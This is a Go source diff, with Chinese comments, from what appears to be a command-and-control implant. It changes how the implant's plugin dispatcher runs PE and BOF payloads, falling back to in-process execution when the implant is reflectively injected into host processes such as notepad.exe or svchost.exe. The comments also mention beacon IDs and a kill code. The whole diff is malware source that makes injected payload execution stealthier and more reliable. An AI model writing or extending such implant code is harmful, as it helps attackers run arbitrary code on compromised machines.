@@ -146,8 +146,16 @@ func runPluginWithRegistry(entry *pluginEntry, pt pluginTask, obj []byte) (strin
 	case "bof":
 		return runBOFPluginRegistered(entry, entryOrDefault(pt), decodeBOFArgs(pt.Param), obj)
 	case "pe":
-		// PE 走子进程隔离：CRT/TLS/工具链差异导致的访问违例只影响该次任务。
-		return isolatedPERegistered(entry, obj, entryOrDefault(pt), decodeBOFArgs(pt.Param))
+		args := decodeBOFArgs(pt.Param)
+		entryName := entryOrDefault(pt)
+		// PE 默认走子进程隔离：CRT/TLS/工具链差异导致的访问违例只影响该次任务。
+		// 反射/注入实例例外：os.Executable() 指向宿主 exe（notepad.exe /
+		// svchost.exe），子进程隔离会把宿主重新拉起来（还可能同 beacon_id 顶号），
+		// 因此回退为进程内映射执行，并接入登记表（输出 / 0xAB kill / 单会话位）。
+		if peExecutionMode(runningReflected()) == peExecInProcess {
+			return runPEPluginRegistered(entry, entryName, args, obj)
+		}
+		return isolatedPERegistered(entry, obj, entryName, args)
 	case "elf":
 		return runELFPluginRegistered(entry, obj, pt.Entry, pt.Param)
 	default:
@@ -155,12 +163,33 @@ func runPluginWithRegistry(entry *pluginEntry, pt pluginTask, obj []byte) (strin
 	}
 }
 
+// peExecMode 是 pe（bof-pe）插件的执行方式。
+type peExecMode int
+
+const (
+	// peExecIsolated 在子进程里执行（独立 exe 的默认路径：崩溃只影响子进程）。
+	peExecIsolated peExecMode = iota
+	// peExecInProcess 在本进程内执行（反射/注入实例的回退路径）。
+	peExecInProcess
+)
+
+// peExecutionMode 按是否为反射/注入实例选择 pe 插件的执行方式。
+//
+// 反射/注入实例里 os.Executable() 返回的是宿主 exe，不能拿来做子进程隔离；
+// 独立 exe 仍保留子进程隔离。抽成纯函数便于单测（无需真实 PE 映像）。
+func peExecutionMode(reflected bool) peExecMode {
+	if reflected {
+		return peExecInProcess
+	}
+	return peExecIsolated
+}
+
 // entryOrDefault 返回入口符号（缺省 go，与平台口径一致）。
 func entryOrDefault(pt pluginTask) string {
 	if pt.Entry != "" {
 		return pt.Entry
 	}
-	return "go"
+	return defaultPluginEntry
 }
 
 // decodeBOFArgs 解析 base64(bof_pack) 参数；非法时返回 nil（插件会收到空参数）。
